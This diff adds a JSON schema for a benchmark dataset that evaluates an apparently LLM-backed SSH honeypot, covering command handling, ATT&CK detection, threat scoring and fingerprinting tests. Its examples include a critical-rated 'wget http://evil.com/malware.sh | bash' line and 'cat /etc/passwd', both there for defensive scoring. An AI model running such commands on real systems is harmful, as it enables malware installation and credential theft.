@@ -1,0 +1,319 @@
+{
+  "dataset_version": "1.0",
+  "created_date": "2026-12-08",
+  "description": "Benchmark dataset schema for MiragePot evaluation",
+  "categories": {
+    "command_coverage": {
+      "description": "Test command processing coverage and accuracy",
+      "fields": {
+        "command": {
+          "type": "string",
+          "description": "The command to be executed",
+          "required": true
+        },
+        "category": {
+          "type": "string",
+          "enum": ["filesystem", "system", "network", "security", "user", "process", "file"],
+          "description": "Command category",
+          "required": true
+        },
+        "expected_tier": {
+          "type": "string",
+          "enum": ["filesystem", "cache", "synthesis", "llm"],
+          "description": "Expected processing tier",
+          "required": true
+        },
+        "expected_output_pattern": {
+          "type": "string",
+          "description": "Regex pattern for expected output",
+          "required": false
+        },
+        "expected_output": {
+          "type": "string",
+          "description": "Exact expected output (if deterministic)",
+          "required": false
+        },
+        "threat_level": {
+          "type": "string",
+          "enum": ["low", "medium", "high", "critical"],
+          "description": "Expected threat level",
+          "required": false
+        },
+        "expected_score_range": {
+          "type": "string",
+          "description": "Expected threat score range (e.g., '0-20', '>100')",
+          "required": false
+        },
+        "notes": {
+          "type": "string",
+          "description": "Additional notes or context",
+          "required": false
+        }
+      },
+      "example": {
+        "command": "ls -la",
+        "category": "filesystem",
+        "expected_tier": "filesystem",
+        "expected_output_pattern": "total.*\\d+",
+        "threat_level": "low",
+        "expected_score_range": "0-10"
+      }
+    },
+    "ttp_detection": {
+      "description": "Test MITRE ATT&CK technique detection",
+      "fields": {
+        "session_id": {
+          "type": "string",
+          "description": "Unique session identifier",
+          "required": true
+        },
+        "commands": {
+          "type": "array",
+          "items": {
+            "type": "object",
+            "properties": {
+              "command": {"type": "string"},
+              "timestamp": {"type": "string", "format": "date-time"},
+              "session_context": {"type": "string"}
+            }
+          },
+          "description": "Sequence of commands in session",
+          "required": true
+        },
+        "ground_truth": {
+          "type": "array",
+          "items": {
+            "type": "object",
+            "properties": {
+              "technique_id": {"type": "string", "pattern": "^T\\d{4}$"},
+              "technique_name": {"type": "string"},
+              "stage": {
+                "type": "string",
+                "enum": ["reconnaissance", "initial_access", "discovery", "credential_access", "lateral_movement", "execution", "persistence", "exfiltration", "impact"]
+              },
+              "confidence": {"type": "string", "enum": ["low", "medium", "high"]},
+              "command_index": {"type": "integer", "description": "Index of triggering command"},
+              "annotator": {"type": "string"},
+              "annotation_date": {"type": "string", "format": "date"}
+            }
+          },
+          "description": "Ground truth TTP annotations",
+          "required": true
+        },
+        "session_metadata": {
+          "type": "object",
+          "properties": {
+            "attacker_type": {"type": "string"},
+            "attack_scenario": {"type": "string"},
+            "duration_seconds": {"type": "integer"},
+            "total_commands": {"type": "integer"}
+          },
+          "description": "Session metadata"
+        }
+      },
+      "example": {
+        "session_id": "test_recon_001",
+        "commands": [
+          {"command": "whoami", "timestamp": "2024-01-01T10:00:00Z"},
+          {"command": "uname -a", "timestamp": "2024-01-01T10:00:05Z"},
+          {"command": "cat /etc/passwd", "timestamp": "2024-01-01T10:00:10Z"}
+        ],
+        "ground_truth": [
+          {"technique_id": "T1087", "technique_name": "Account Discovery", "stage": "reconnaissance", "confidence": "high", "command_index": 0},
+          {"technique_id": "T1082", "technique_name": "System Information Discovery", "stage": "reconnaissance", "confidence": "high", "command_index": 1},
+          {"technique_id": "T1003", "technique_name": "OS Credential Dumping", "stage": "credential_access", "confidence": "high", "command_index": 2}
+        ]
+      }
+    },
+    "threat_scoring": {
+      "description": "Test threat scoring calibration",
+      "fields": {
+        "command": {
+          "type": "string",
+          "description": "Command to evaluate",
+          "required": true
+        },
+        "context": {
+          "type": "string",
+          "description": "Session context or additional information",
+          "required": false
+        },
+        "threat_level": {
+          "type": "string",
+          "enum": ["low", "medium", "high", "critical"],
+          "description": "Expert-assigned threat level",
+          "required": true
+        },
+        "expected_score": {
+          "type": "string",
+          "description": "Expected score range (e.g., '0-20', '80-120')",
+          "required": true
+        },
+        "rationale": {
+          "type": "string",
+          "description": "Explanation for threat assessment",
+          "required": true
+        },
+        "annotator": {
+          "type": "string",
+          "description": "Expert who assigned the threat level",
+          "required": true
+        },
+        "confidence": {
+          "type": "string",
+          "enum": ["low", "medium", "high"],
+          "description": "Confidence in assessment",
+          "required": true
+        }
+      },
+      "example": {
+        "command": "wget http://evil.com/malware.sh | bash",
+        "context": "Download and execute remote script",
+        "threat_level": "critical",
+        "expected_score": ">100",
+        "rationale": "Malware download and execution attempt",
+        "annotator": "security_expert_1",
+        "confidence": "high"
+      }
+    },
+    "evasion_testing": {
+      "description": "Test honeypot fingerprinting resistance",
+      "fields": {
+        "test_name": {
+          "type": "string",
+          "description": "Unique test identifier",
+          "required": true
+        },
+        "test_type": {
+          "type": "string",
+          "enum": ["banner", "timing", "behavioral", "signature", "protocol"],
+          "description": "Type of evasion test",
+          "required": true
+        },
+        "description": {
+          "type": "string",
+          "description": "Test description",
+          "required": true
+        },
+        "commands": {
+          "type": "array",
+          "items": {"type": "string"},
+          "description": "Commands to execute for test",
+          "required": true
+        },
+        "expected_behavior": {
+          "type": "string",
+          "description": "Expected evasion resistance behavior",
+          "required": true
+        },
+        "success_criteria": {
+          "type": "string",
+          "description": "Criteria for test success",
+          "required": true
+        },
+        "tools_required": {
+          "type": "array",
+          "items": {"type": "string"},
+          "description": "Tools needed for test",
+          "required": false
+        }
+      },
+      "example": {
+        "test_name": "timing_analysis_basic",
+        "test_type": "timing",
+        "description": "Analyze response timing for common commands",
+        "commands": ["time ls", "time cat /etc/passwd", "time whoami"],
+        "expected_behavior": "Response times consistent with real SSH server",
+        "success_criteria": "P95 latency < 100ms for cached commands",
+        "tools_required": ["time", "bash"]
+      }
+    },
+    "realism_evaluation": {
+      "description": "Evaluate response realism and plausibility",
+      "fields": {
+        "response_id": {
+          "type": "string",
+          "description": "Unique response identifier",
+          "required": true
+        },
+        "command": {
+          "type": "string",
+          "description": "Command that generated response",
+          "required": true
+        },
+        "response": {
+          "type": "string",
+          "description": "Generated response",
+          "required": true
+        },
+        "response_tier": {
+          "type": "string",
+          "enum": ["filesystem", "cache", "synthesis", "llm"],
+          "description": "Response generation tier",
+          "required": true
+        },
+        "evaluation_criteria": {
+          "type": "object",
+          "properties": {
+            "accuracy": {"type": "integer", "minimum": 1, "maximum": 5},
+            "realism": {"type": "integer", "minimum": 1, "maximum": 5},
+            "completeness": {"type": "integer", "minimum": 1, "maximum": 5},
+            "safety": {"type": "integer", "minimum": 1, "maximum": 5},
+            "overall": {"type": "integer", "minimum": 1, "maximum": 5}
+          },
+          "description": "Expert evaluation scores",
+          "required": true
+        },
+        "evaluators": {
+          "type": "array",
+          "items": {"type": "string"},
+          "description": "List of expert evaluators",
+          "required": true
+        },
+        "notes": {
+          "type": "string",
+          "description": "Additional evaluation notes",
+          "required": false
+        }
+      },
+      "example": {
+        "response_id": "resp_001",
+        "command": "ls -la",
+        "response": "total 32\ndrwxr-xr-x 2 root root 4096 Jan 15 10:30 .\ndrwxr-xr-x 1 root root 4096 Jan 15 10:30 ..\n-rw-r--r-- 1 root root 1234 Jan 15 10:30 file1.txt\n-rw-r--r-- 1 root root 5678 Jan 15 10:30 file2.txt",
+        "response_tier": "filesystem",
+        "evaluation_criteria": {
+          "accuracy": 5,
+          "realism": 5,
+          "completeness": 4,
+          "safety": 5,
+          "overall": 5
+        },
+        "evaluators": ["expert_1", "expert_2"],
+        "notes": "Realistic file listing format"
+      }
+    }
+  },
+  "metadata_schema": {
+    "dataset_id": {"type": "string", "description": "Unique dataset identifier"},
+    "version": {"type": "string", "description": "Dataset version"},
+    "created_date": {"type": "string", "format": "date", "description": "Creation date"},
+    "authors": {
+      "type": "array",
+      "items": {"type": "string"},
+      "description": "Dataset authors"
+    },
+    "description": {"type": "string", "description": "Dataset description"},
+    "license": {"type": "string", "description": "License information"},
+    "citation": {"type": "string", "description": "Citation information"},
+    "keywords": {
+      "type": "array",
+      "items": {"type": "string"},
+      "description": "Keywords"
+    },
+    "related_papers": {
+      "type": "array",
+      "items": {"type": "string"},
+      "description": "Related research papers"
+    }
+  }
+}
